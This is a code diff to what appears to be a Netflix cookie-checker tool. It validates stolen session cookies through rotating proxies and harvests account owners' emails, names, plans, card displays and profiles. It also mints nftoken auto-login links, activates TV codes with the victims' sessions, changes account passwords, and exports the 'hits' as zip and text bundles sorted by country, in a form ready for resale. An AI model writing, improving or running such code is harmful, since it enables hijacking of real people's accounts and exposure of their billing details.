+    cc = (
+        userinfo.get("countryOfSignup")
+        or userinfo.get("currentCountry")
+        or userinfo.get("country")
+        or combo_meta.get("country")
+        or _deep_find(react_ctx, ["countryOfSignup", "currentCountry", "countryCode", "country"])
+    )
+    if not cc:
+        m = re.search(r'"country(?:OfSignup|Code)?"\s*:\s*"([A-Za-z]{2})"', decoded)
+        if m:
+            cc = m.group(1)
+    if not cc:
+        for hk, hv in (resp_headers or {}).items():
+            if hk.lower() in ("x-netflix-country", "x-country-code") and hv:
+                cc = hv.strip()
+                break
+    cc = str(cc).upper() if cc else "XX"
+    if len(cc) > 2:
+        cc = cc[:2]
+    country_full = COUNTRY_NAMES.get(cc, cc)
+
+    plan_name = plan_info.get("plan_name") or growth_info.get("plan_name") or "UNKNOWN"
+    quality = plan_info.get("quality") or "N/A"
+    max_streams = plan_info.get("max_streams") or "N/A"
+
+    if growth_info.get("canonical_plan"):
+        canon = growth_info["canonical_plan"]
+        plan_name = canon["name"]
+        quality = quality if quality != "N/A" else canon["quality"]
+        max_streams = max_streams if max_streams != "N/A" else str(canon["streams"])
+    else:
+        pl = plan_name.lower()
+        for k, v in PLAN_MAP.items():
+            if k in pl:
+                plan_name = v["name"]
+                if quality == "N/A":
+                    quality = v["quality"]
+                if max_streams == "N/A":
+                    max_streams = str(v["streams"])
+                break
+
+    if quality == "N/A":
+        q = _deep_find(react_ctx, ["videoQuality"])
+        if q:
+            quality = QUALITY_MAP.get(str(q).upper(), str(q))
+    if max_streams == "N/A":
+        ms = _deep_find(react_ctx, ["maxStreams"])
+        if ms is not None:
+            max_streams = str(ms)
+
+    extra_members = plan_info.get("num_extra_members", 0) or 0
+    if not extra_members:
+        ne = _deep_find(react_ctx, ["numExtraMembers"])
+        if ne is not None and str(ne).isdigit():
+            extra_members = int(ne)
+
+    ms_status = (
+        userinfo.get("membershipStatus")
+        or _deep_find(react_ctx, ["membershipStatus"])
+        or ""
+    )
+    ms_status = str(ms_status).upper()
+
+    final_status = "HIT"
+    if ms_status in ("FORMER_MEMBER", "NEVER_MEMBER", "VOLUNTARILY_CANCELLED", "CANCELLED"):
+        final_status = "FREE"
+    elif ms_status in ("ON_HOLD", "PAYMENT_HOLD", "PAYMENT_DUE", "SUSPENDED"):
+        final_status = "ON_HOLD"
+
+    is_on_hold = plan_info.get("is_on_hold") or growth_hold.get("is_on_hold")
+    if is_on_hold and final_status == "HIT":
+        final_status = "ON_HOLD"
+
+    is_4k = "4K" in quality or "UHD" in quality or "PREMIUM" in plan_name.upper()
+    if is_4k:
+        tier = "ULTRA_PREMIUM" if extra_members > 0 else "PREMIUM"
+    elif "STANDARD" in plan_name.upper() or "1080" in quality:
+        tier = "STANDARD"
+    else:
+        tier = "BASIC"
+
+    since = (
+        userinfo.get("memberSince")
+        or growth_info.get("member_since")
+        or _deep_find(react_ctx, ["memberSince"])
+        or "Unknown"
+    )
+    since = _parse_date(since) if since and since != "Unknown" else "Unknown"
+
+    nextbill = (
+        plan_info.get("next_billing")
+        or growth_info.get("next_billing")
+        or "Unknown"
+    )
+    price = (
+        plan_info.get("price")
+        or _deep_find(react_ctx, ["planPrice", "formattedPlanPrice", "price"])
+        or "Unknown"
+    )
+    if price and price != "Unknown":
+        price = _clean_price(str(price))
+
+    card_display = pay_info.get("payment") or "N/A"
+    owner_name = "N/A"
+    if userinfo.get("firstName"):
+        owner_name = " ".join(
+            x for x in (userinfo.get("firstName"), userinfo.get("lastName")) if x
+        )
+
+    verified = str(
+        userinfo.get(
+            "emailVerified",
+            userinfo.get("isEmailVerified", userinfo.get("verified", "false")),
+        )
+    ).lower()
+    if verified not in ("true", "false"):
+        verified = "true" if verified in ("1", "yes") else "false"
+
+    return {
+        "email": email,
+        "owner_name": owner_name,
+        "plan_name": plan_name,
+        "quality": quality,
+        "max_streams": max_streams,
+        "extra_members": extra_members,
+        "cc": cc,
+        "country_full": country_full,
+        "final_status": final_status,
+        "ms_status": ms_status or "CURRENT_MEMBER",
+        "tier": tier,
+        "since": since,
+        "nextbill": nextbill,
+        "price": price,
+        "card_display": card_display,
+        "pnames": pnames,
+        "pcount": pcount,
+        "verified": verified,
+    }
+
+
+def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckResult:
     cookie_text = cookie_text.strip()
     combo = parse_combo_line(cookie_text)
     if combo:
@@ -1123,163 +1154,94 @@ def check_cookie_logic(
         )
     if not any(k in cookies for k in _SESSION_KEYS):
         return CheckResult(
-            status="INVALID",
-            msg="No session cookies",
-            cookie=clean_cookie_str,
+            status="INVALID", msg="No session cookies", cookie=clean_cookie_str
         )
 
     proxies = parse_proxy(proxy) if proxy else None
-    session = get_session()
-    session.cookies.clear()
+    session = _new_session()
     for k, v in cookies.items():
         _set_cookie_safe(session, k, v)
 
-    url = "https://www.netflix.com/account/membership"
+    urls = [NETFLIX_URL, NETFLIX_ACCOUNT_URL, NETFLIX_YOUR_ACCOUNT_URL]
+    last_err = "No response"
+    html_text = ""
+    final_url = ""
+    resp_headers = {}
+
     try:
-        if HAS_CURL:
-            r = session.get(
-                url,
-                timeout=(CONNECT_TIMEOUT, READ_TIMEOUT),
-                proxies=proxies,
-                verify=False,
-            )
-        else:
-            r = session.get(
-                url,
-                timeout=(CONNECT_TIMEOUT, READ_TIMEOUT),
-                allow_redirects=True,
-                proxies=proxies,
-                verify=False,
-            )
-    except Exception as e:
+        for url in urls:
+            try:
+                r = session.get(
+                    url,
+                    timeout=(CONNECT_TIMEOUT, READ_TIMEOUT),
+                    proxies=proxies,
+                    verify=False,
+                    allow_redirects=True,
+                )
+            except Exception as e:
+                last_err = f"Network: {type(e).__name__}"
+                continue
+
+            if r.status_code in (403, 407, 429):
+                return CheckResult(
+                    status="BLOCKED",
+                    msg=f"HTTP {r.status_code}",
+                    cookie=clean_cookie_str,
+                    proxy_used=proxy or "",
+                )
+            if r.status_code != 200:
+                last_err = f"HTTP {r.status_code}"
+                continue
+
+            html_text = r.text or ""
+            final_url = str(r.url or "")
+            resp_headers = dict(r.headers or {})
+
+            if "/login" in final_url.lower():
+                return CheckResult(
+                    status="EXPIRED",
+                    msg="Dead Cookie",
+                    cookie=clean_cookie_str,
+                    proxy_used=proxy or "",
+                )
+
+            if html_text and (
+                "userInfo" in html_text
+                or "reactContext" in html_text
+                or "MemberPlan" in html_text
+                or "Growth" in html_text
+            ):
+                break
+    finally:
+        with contextlib.suppress(Exception):
+            session.close()
+
+    if not html_text:
         return CheckResult(
-            status="ERROR",
-            msg=f"Network: {type(e).__name__}",
-            cookie=clean_cookie_str,
+            status="ERROR", msg=last_err, cookie=clean_cookie_str,
             proxy_used=proxy or "",
         )
 
-    if r.status_code in (403, 407, 429):
+    if "/login" in final_url.lower():
+        return CheckResult(
+            status="EXPIRED", msg="Dead Cookie", cookie=clean_cookie_str,
+            proxy_used=proxy or "",
+        )
+
+    if not (
+        "userInfo" in html_text
+        or "reactContext" in html_text
+        or "MemberPlan" in html_text
+        or "Growth" in html_text
+    ):
         return CheckResult(
             status="BLOCKED",
-            msg=f"HTTP {r.status_code}",
-            cookie=clean_cookie_str,
-            proxy_used=proxy or "",
-        )
-    if r.status_code != 200:
-        return CheckResult(
-            status="ERROR",
-            msg=f"HTTP {r.status_code}",
-            cookie=clean_cookie_str,
-            proxy_used=proxy or "",
-        )
-    if "login" in r.url.lower():
-        return CheckResult(
-            status="EXPIRED",
-            msg="Dead Cookie",
+            msg="Unexpected page (proxy/captcha?)",
             cookie=clean_cookie_str,
             proxy_used=proxy or "",
         )
 
-    html_text = r.text
-    userinfo = _extract_userinfo(html_text)
-    ms_status = (userinfo.get("membershipStatus") or "").upper()
-
-    final_status = "HIT"
-    if ms_status in (
-        "FORMER_MEMBER",
-        "NEVER_MEMBER",
-        "VOLUNTARILY_CANCELLED",
-        "CANCELLED",
-    ):
-        final_status = "FREE"
-    elif ms_status in (
-        "ON_HOLD",
-        "PAYMENT_HOLD",
-        "PAYMENT_DUE",
-        "SUSPENDED",
-    ):
-        final_status = "ON_HOLD"
-
-    plan_info = _extract_member_plan(html_text)
-    growth_info = _extract_growth_account(html_text)
-    growth_hold = _extract_growth_hold(html_text)
-    pay_info = _extract_payment_info(html_text)
-
-    plan_name = (
-        plan_info.get("plan_name")
-        or growth_info.get("plan_name")
-        or "UNKNOWN"
-    )
-    quality = plan_info.get("quality") or "N/A"
-    max_streams = plan_info.get("max_streams") or "N/A"
-
-    if growth_info.get("canonical_plan"):
-        canon = growth_info["canonical_plan"]
-        plan_name = canon["name"]
-        quality = quality or canon["quality"]
-        max_streams = max_streams or str(canon["streams"])
-    else:
-        pl = plan_name.lower()
-        for k, v in PLAN_MAP.items():
-            if k in pl:
-                plan_name = v["name"]
-                break
-
-    extra_members = plan_info.get("num_extra_members", 0)
-
-    is_4k = (
-        "4K" in quality
-        or "UHD" in quality
-        or "PREMIUM" in plan_name.upper()
-    )
-    has_extra = extra_members > 0
-    if is_4k:
-        tier = "ULTRA_PREMIUM" if has_extra else "PREMIUM"
-    elif "STANDARD" in plan_name.upper() or "1080" in quality:
-        tier = "STANDARD"
-    else:
-        tier = "BASIC"
-
-    is_on_hold = plan_info.get("is_on_hold") or growth_hold.get("is_on_hold")
-    if is_on_hold and final_status == "HIT":
-        final_status = "ON_HOLD"
-
-    email = (
-        userinfo.get("emailAddress")
-        or file_meta.get("email")
-        or "Hidden"
-    )
-    cc = (
-        userinfo.get("countryOfSignup")
-        or file_meta.get("country")
-        or "XX"
-    ).upper()
-    country_full = COUNTRY_NAMES.get(cc, cc)
-    since = (
-        userinfo.get("memberSince")
-        or growth_info.get("member_since")
-        or "Unknown"
-    )
-    nextbill = (
-        plan_info.get("next_billing")
-        or growth_info.get("next_billing")
-        or "Unknown"
-    )
-    price = plan_info.get("price") or "Unknown"
-
-    pnames, pcount = _extract_profiles_list(html_text)
-
-    verified = str(
-        userinfo.get(
-            "emailVerified",
-            userinfo.get(
-                "isEmailVerified", userinfo.get("verified", "false")
-            ),
-        )
-    ).lower()
-    if verified not in ("true", "false"):
-        verified = "true" if verified in ("1", "yes") else "false"
+    details = _extract_all_details(html_text, file_meta, resp_headers)
 
     nft_res = generate_nftoken(cookies, proxy)
     if not nft_res.get("success"):
@@ -1295,100 +1257,104 @@ def check_cookie_logic(
                 "mobile_url": f"https://www.netflix.com/unsupported?nftoken={tok_val}",
             }
 
+    token = nft_res.get("token", "N/A")
     pc_url = nft_res.get("pc_url") or "https://www.netflix.com/login"
-    mobile_url = nft_res.get("mobile_url") or "https://www.netflix.com/login"
+    phone_url = nft_res.get("mobile_url") or "https://www.netflix.com/unsupported"
 
     return CheckResult(
-        status=final_status,
-        msg=final_status,
-        email=email,
-        plan=plan_name,
-        tier=tier,
-        country_code=cc,
-        country_name=country_full,
-        next_billing=nextbill,
-        price=price,
-        card_display=pay_info.get("payment", "N/A"),
-        profiles=pcount,
-        profile_names=", ".join(pnames),
-        profile_name=pnames[0] if pnames else "N/A",
-        member_since=since,
-        video_quality=quality,
-        screens=max_streams,
-        member_status=ms_status or "CURRENT_MEMBER",
+        status=details["final_status"],
+        msg=details["final_status"],
+        email=details["email"],
+        owner_name=details["owner_name"],
+        plan=details["plan_name"],
+        tier=details["tier"],
+        country_code=details["cc"],
+        country_name=details["country_full"],
+        next_billing=details["nextbill"],
+        price=details["price"],
+        card_display=details["card_display"],
+        profiles=details["pcount"],
+        profile_names=", ".join(details["pnames"]) if details["pnames"] else "N/A",
+        profile_name=details["pnames"][0] if details["pnames"] else "N/A",
+        member_since=details["since"],
+        video_quality=details["quality"],
+        screens=details["max_streams"],
+        member_status=details["ms_status"],
         login_url=pc_url,
-        mobile_login_url=mobile_url,
-        nftoken=nft_res.get("token", "N/A"),
+        pc_url=pc_url,
+        phone_url=phone_url,
+        nftoken=token,
         cookie=clean_cookie_str,
         proxy_used=proxy or "",
         attempts=1,
-        extra_members=extra_members,
-        verified=verified,
+        extra_members=details["extra_members"],
+        verified=details["verified"],
         issues=[],
     )
 
 
-def check_with_retry(
-    cookie_text: str,
-    proxy_pool: ProxyPool,
-    retry_count: int,
-    stop_flag: threading.Event,
-) -> CheckResult:
+def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
+                     retry_count: int, stop_flag: threading.Event) -> CheckResult:
+    max_attempts = max(1, retry_count)
+    if proxy_pool and proxy_pool.has:
+        max_attempts = max(max_attempts, 4)
+
     last = CheckResult(
         status="ERROR",
-        msg="Exhausted retries",
+        msg="No attempts made",
         cookie=format_clean_cookie(cookie_text),
     )
-    for attempt in range(1, retry_count + 1):
-        if stop_flag.is_set():
+
+    for attempt in range(1, max_attempts + 1):
+        if stop_flag and stop_flag.is_set():
+            last.msg = "Stopped"
             break
-        proxy = proxy_pool.get() if proxy_pool.has else None
+
+        proxy = proxy_pool.get() if (proxy_pool and proxy_pool.has) else None
         try:
             result = check_cookie_logic(cookie_text, proxy=proxy)
         except Exception as e:
             result = CheckResult(
                 status="ERROR",
-                msg=str(e),
+                msg=f"{type(e).__name__}: {e}",
                 cookie=format_clean_cookie(cookie_text),
             )
+
         result.attempts = attempt
-        if result.status in (
-            "HIT",
-            "ON_HOLD",
-            "FREE",
-            "EXPIRED",
-            "INVALID",
-        ):
+        last = result
+
+        if result.status in ("HIT", "ON_HOLD", "FREE"):
             return result
+
         if result.status == "BLOCKED":
             if proxy:
-                proxy_pool.kill(proxy)
+                proxy_pool.mark_failed(proxy)
             continue
+
         if result.status == "ERROR":
             if proxy:
                 proxy_pool.mark_failed(proxy)
             continue
-        last = result
+
+        if result.status in ("EXPIRED", "INVALID"):
+            if proxy and proxy_pool and proxy_pool.has and attempt == 1:
+                proxy_pool.mark_failed(proxy)
+                continue
+            return result
+
+    if not last.msg:
+        last.msg = f"Failed after {max_attempts} attempts"
     return last
 
 
-# ============================================================
-# ==================== TV ACTIVATION =========================
-# ============================================================
+# ===== TV & Password =====
 
-def tv_activate(
-    cookies_list,
-    code,
-    proxy_pool=None,
-    stop_flag=None,
-    progress_cb=None,
-):
+def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb=None):
     code = re.sub(r"\D", "", (code or "").strip())[:12]
     if not code:
         return False, "TV code must contain numbers.", None
 
     last_error = "Unknown failure"
-
     for i, (email, cookie) in enumerate(cookies_list):
         if stop_flag and stop_flag.is_set():
             return False, "Stopped by user.", None
@@ -1481,61 +1447,36 @@ def tv_activate(
                         )
                     txt = r.text.lower()
 
-                    if any(
-                        p in txt
-                        for p in (
-                            '"success":true',
-                            '"isactivated":true',
-                            '"activated":true',
-                            "successfully activated",
-                            "tv code has been",
-                            "code has been activated",
-                            "you can now stream",
-                        )
-                    ):
+                    if any(p in txt for p in (
+                        '"success":true',
+                        '"isactivated":true',
+                        '"activated":true',
+                        "successfully activated",
+                        "tv code has been",
+                        "code has been activated",
+                        "you can now stream",
+                    )):
                         if (
                             "invalid" not in txt
                             and "expired" not in txt
                             and '"error"' not in txt[:300]
                         ):
-                            return (
-                                True,
-                                f"TV Code {code} activated with {email}!",
-                                email,
-                            )
+                            return True, f"TV Code {code} activated with {email}!", email
 
-                    if any(
-                        k in txt
-                        for k in (
-                            "invalid",
-                            "expired",
-                            "not found",
-                            "incorrect",
-                        )
-                    ):
+                    if any(k in txt for k in ("invalid", "expired", "not found", "incorrect")):
                         last_error = "Invalid or expired TV code"
                         break
 
-                    if any(
-                        k in txt
-                        for k in (
-                            "sign in",
-                            "login required",
-                            "unauthorized",
-                            "must be logged in",
-                        )
-                    ):
+                    if any(k in txt for k in (
+                        "sign in", "login required", "unauthorized", "must be logged in"
+                    )):
                         last_error = "Cookie lacks TV activation permission"
                         cookie_blocked = True
                         break
 
                     if r.status_code == 200:
-                        snippet = re.sub(
-                            r"\s+", " ", r.text[:200]
-                        ).strip()
-                        last_error = (
-                            f"No success marker. Response: {snippet}"
-                        )
+                        snippet = re.sub(r"\s+", " ", r.text[:200]).strip()
+                        last_error = f"No success marker. Response: {snippet}"
                 except Exception as e:
                     last_error = f"{type(e).__name__}: {e}"
                     continue
@@ -1550,10 +1491,6 @@ def tv_activate(
 
     return False, f"TV activation failed → {last_error}", None
 
-
-# ============================================================
-# ==================== PASSWORD CHANGER ======================
-# ============================================================
 
 def change_password(netflix_id, old_pw, new_pw, proxy=None):
     proxies = parse_proxy(proxy) if proxy else None
@@ -1581,20 +1518,13 @@ def change_password(netflix_id, old_pw, new_pw, proxy=None):
             data = res.json()
             if data.get("success") or "success" in res.text.lower():
                 return True, "Password changed successfully!"
-            return False, data.get(
-                "error", "Unknown error (check old password)"
-            )
-        return (
-            False,
-            f"HTTP {res.status_code}: Old password might be wrong or API changed.",
-        )
+            return False, data.get("error", "Unknown error (check old password)")
+        return False, f"HTTP {res.status_code}: Old password might be wrong or API changed."
     except Exception as e:
         return False, f"Error: {e}"
 
 
-# ============================================================
-# ==================== DATABASE ==============================
-# ============================================================
+# ===== DB =====
 
 _HITS_SCHEMA = [
     ("email", "TEXT PRIMARY KEY"),
@@ -1614,7 +1544,8 @@ _HITS_SCHEMA = [
     ("screens", "TEXT"),
     ("member_status", "TEXT"),
     ("login_url", "TEXT"),
-    ("mobile_login_url", "TEXT"),
+    ("pc_url", "TEXT"),
+    ("phone_url", "TEXT"),
     ("nftoken", "TEXT"),
     ("cookie", "TEXT"),
     ("extra_members", "INTEGER"),
@@ -1626,121 +1557,176 @@ _HITS_COLS = [name for name, _ in _HITS_SCHEMA]
 
 
 def init_db(db_path="netflix_hits.db"):
-    conn = sqlite3.connect(db_path)
-    try:
-        cols = ", ".join(f"{n} {t}" for n, t in _HITS_SCHEMA)
-        conn.execute(f"CREATE TABLE IF NOT EXISTS hits ({cols})")
-        existing = {r[1] for r in conn.execute("PRAGMA table_info(hits)")}
-        for name, typ in _HITS_SCHEMA:
-            if name not in existing:
-                try:
-                    base_type = typ.split("PRIMARY KEY")[0].strip()
-                    conn.execute(
-                        f"ALTER TABLE hits ADD COLUMN {name} {base_type}"
-                    )
-                except Exception:
-                    pass
-        conn.commit()
-    finally:
-        conn.close()
+    with _DB_LOCK:
+        conn = sqlite3.connect(db_path)
+        try:
+            cols = ", ".join(f"{n} {t}" for n, t in _HITS_SCHEMA)
+            conn.execute(f"CREATE TABLE IF NOT EXISTS hits ({cols})")
+            existing = {r[1] for r in conn.execute("PRAGMA table_info(hits)")}
+            for name, typ in _HITS_SCHEMA:
+                if name not in existing:
+                    try:
+                        base_type = typ.split("PRIMARY KEY")[0].strip()
+                        conn.execute(f"ALTER TABLE hits ADD COLUMN {name} {base_type}")
+                    except Exception:
+                        pass
+            conn.commit()
+        finally:
+            conn.close()
 
 
 def save_hit_db(r: CheckResult, db_path="netflix_hits.db"):
     if r.status not in ("HIT", "ON_HOLD", "FREE"):
         return
-    try:
-        conn = sqlite3.connect(db_path)
-        placeholders = ",".join("?" * len(_HITS_COLS))
-        conn.execute(
-            f"INSERT OR REPLACE INTO hits ({','.join(_HITS_COLS)}) VALUES ({placeholders})",
-            (
-                r.email,
-                r.status,
-                r.tier,
-                r.country_code,
-                r.country_name,
-                r.plan,
-                r.price,
-                r.next_billing,
-                r.card_display,
-                r.profiles,
-                r.profile_names,
-                getattr(r, "profile_name", "N/A"),
-                r.member_since,
-                r.video_quality,
-                r.screens,
-                r.member_status,
-                r.login_url,
-                getattr(r, "mobile_login_url", "N/A"),
-                r.nftoken,
-                r.cookie,
-                r.extra_members,
-                getattr(r, "verified", "false"),
-                datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-            ),
-        )
-        conn.commit()
-        conn.close()
-    except Exception:
-        pass
+    with _DB_LOCK:
+        try:
+            conn = sqlite3.connect(db_path, timeout=15)
+            placeholders = ",".join("?" * len(_HITS_COLS))
+            conn.execute(
+                f"INSERT OR REPLACE INTO hits ({','.join(_HITS_COLS)}) VALUES ({placeholders})",
+                (
+                    r.email, r.status, r.tier, r.country_code, r.country_name, r.plan,
+                    r.price, r.next_billing, r.card_display, r.profiles, r.profile_names,
+                    r.profile_name, r.member_since, r.video_quality, r.screens,
+                    r.member_status, r.login_url, r.pc_url, r.phone_url, r.nftoken,
+                    r.cookie, r.extra_members, r.verified,
+                    datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+                ),
+            )
+            conn.commit()
+            conn.close()
+        except Exception:
+            pass
 
 
-# ============================================================
-# ==================== EXPORT ================================
-# ============================================================
+# ===== Export =====
 
-def build_hits_zip(hits) -> io.BytesIO:
+def _pc_url(r: CheckResult) -> str:
+    if r.pc_url and r.pc_url != "N/A":
+        return r.pc_url
+    if r.login_url and r.login_url != "N/A" and "login" not in r.login_url:
+        return r.login_url
+    if r.nftoken and r.nftoken != "N/A":
+        return f"https://www.netflix.com/account?nftoken={r.nftoken}"
+    return "https://www.netflix.com/login"
+
+
+def _phone_url(r: CheckResult) -> str:
+    if r.phone_url and r.phone_url != "N/A":
+        return r.phone_url
+    if r.nftoken and r.nftoken != "N/A":
+        return f"https://www.netflix.com/unsupported?nftoken={r.nftoken}"
+    return "https://www.netflix.com/unsupported"
+
+
+def build_results_zip(hits) -> io.BytesIO:
     zb = io.BytesIO()
-    all_lines = []
-    struct = defaultdict(lambda: defaultdict(list))
-
+    by_country = defaultdict(list)
     for r in hits:
-        struct[r.tier or "OTHER"][(r.country_code or "XX").upper()].append(r)
-        all_lines.append(
-            f"Email: {r.email}\n"
-            f"Plan: {r.plan}\n"
-            f"Status: {r.status}\n"
-            f"Tier: {r.tier}\n"
-            f"Country: {r.country_code} - {r.country_name}\n"
-            f"Price: {r.price}\n"
-            f"Next billing: {r.next_billing}\n"
-            f"Quality: {r.video_quality}\n"
-            f"Screens: {r.screens}\n"
-            f"Profiles: {r.profiles} ({r.profile_names})\n"
-            f"Member since: {r.member_since}\n"
-            f"Verified: {getattr(r, 'verified', 'false')}\n"
-            f"Cookie: {r.cookie}\n"
-            f"PC Login: {r.login_url}\n"
-            f"Phone Login: {getattr(r, 'mobile_login_url', 'N/A')}"
-        )
+        cc = (r.country_code or "XX").upper()
+        by_country[cc].append(r)
 
     with zipfile.ZipFile(zb, "w", zipfile.ZIP_DEFLATED) as z:
-        if all_lines:
-            z.writestr(
-                "Hits_Netflix.txt",
-                "\n\n".join(all_lines).encode("utf-8", "replace"),
+        detailed = []
+        links = []
+        clean = []
+        for r in hits:
+            label = country_label(r.country_code, r.country_name)
+            flag = country_flag(r.country_code)
+            detailed.append(
+                f"{flag} Email: {r.email}\n"
+                f"Status: {r.status}\n"
+                f"Plan: {r.plan}\n"
+                f"Tier: {r.tier}\n"
+                f"Country: {label}\n"
+                f"Price: {r.price}\n"
+                f"Next billing: {r.next_billing}\n"
+                f"Quality: {r.video_quality} x {r.screens}\n"
+                f"Profiles: {r.profiles} ({r.profile_names})\n"
+                f"Member since: {r.member_since}\n"
+                f"Card: {r.card_display}\n"
+                f"Extra members: {r.extra_members}\n"
+                f"Verified: {r.verified}\n"
+                f"PC Login: {_pc_url(r)}\n"
+                f"Phone Login: {_phone_url(r)}\n"
+                f"Cookie: {r.cookie}\n"
             )
-        for tier, countries in struct.items():
-            for cc, group in countries.items():
-                txt = "\n\n".join(
-                    f"Email: {r.email}\n"
-                    f"Plan: {r.plan}\n"
-                    f"Status: {r.status}\n"
-                    f"Country: {r.country_code} - {r.country_name}\n"
-                    f"Price: {r.price}\n"
-                    f"Next billing: {r.next_billing}\n"
-                    f"Quality: {r.video_quality}\n"
-                    f"Screens: {r.screens}\n"
-                    f"Profiles: {r.profiles} ({r.profile_names})\n"
-                    f"Member since: {r.member_since}\n"
-                    f"Verified: {getattr(r, 'verified', 'false')}\n"
-                    f"Cookie: {r.cookie}\n"
-                    f"PC Login: {r.login_url}\n"
-                    f"Phone Login: {getattr(r, 'mobile_login_url', 'N/A')}"
-                    for r in group
-                )
-                z.writestr(
-                    f"{tier}/{cc}.txt", txt.encode("utf-8", "replace")
-                )
+            links.append(
+                f"{flag} {r.email} | {label} | "
+                f"PC: {_pc_url(r)} | Phone: {_phone_url(r)}"
+            )
+            clean.append(
+                f"{flag} {r.email} | {r.status} | {r.plan} | "
+                f"{r.country_code} | {r.cookie}"
+            )
+
+        z.writestr("All_Hits_Detailed.txt",
+                   "\n\n".join(detailed).encode("utf-8", "replace"))
+        z.writestr("Login_Links.txt",
+                   "\n".join(links).encode("utf-8", "replace"))
+        z.writestr("Cookies_Clean.txt",
+                   "\n".join(clean).encode("utf-8", "replace"))
+
+        for cc, group in sorted(by_country.items()):
+            flag = country_flag(cc)
+            cname = COUNTRY_NAMES.get(cc, cc)
+            header = (
+                f"{flag} {cc} - {cname}\n"
+                f"Total accounts: {len(group)}\n"
+                + "=" * 48
+                + "\n\n"
+            )
+            body = "\n\n".join(
+                f"{flag} Email: {r.email}\n"
+                f"Status: {r.status}\n"
+                f"Plan: {r.plan}\n"
+                f"Tier: {r.tier}\n"
+                f"Country: {flag} {r.country_code} - {r.country_name}\n"
+                f"Price: {r.price}\n"
+                f"Next billing: {r.next_billing}\n"
+                f"Quality: {r.video_quality} x {r.screens}\n"
+                f"Profiles: {r.profiles} ({r.profile_names})\n"
+                f"Member since: {r.member_since}\n"
+                f"Card: {r.card_display}\n"
+                f"PC Login: {_pc_url(r)}\n"
+                f"Phone Login: {_phone_url(r)}\n"
+                f"Cookie: {r.cookie}"
+                for r in group
+            )
+            fname = f"{flag} {cc} - {cname}.txt"
+            z.writestr(fname, (header + body).encode("utf-8", "replace"))
     zb.seek(0)
     return zb
+
+
+def build_results_txt(hits) -> bytes:
+    lines = [
+        "🌍 Netflix Checker Results",
+        f"Generated: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}",
+        f"Total accounts: {len(hits)}",
+        "=" * 50,
+        "",
+    ]
+    for r in hits:
+        label = country_label(r.country_code, r.country_name)
+        flag = country_flag(r.country_code)
+        lines.append(
+            f"{flag} Email: {r.email}\n"
+            f"Status: {r.status}\n"
+            f"Plan: {r.plan}\n"
+            f"Tier: {r.tier}\n"
+            f"Country: {label}\n"
+            f"Price: {r.price}\n"
+            f"Next billing: {r.next_billing}\n"
+            f"Quality: {r.video_quality} x {r.screens}\n"
+            f"Profiles: {r.profiles} ({r.profile_names})\n"
+            f"Member since: {r.member_since}\n"
+            f"Card: {r.card_display}\n"
+            f"Extra members: {r.extra_members}\n"
+            f"Verified: {r.verified}\n"
+            f"PC Login URL: {_pc_url(r)}\n"
+            f"Phone Login URL: {_phone_url(r)}\n"
+            f"Cookie: {r.cookie}\n"
+            "----------------------------------------"
+        )
+    return "\n".join(lines).encode("utf-8", "replace")
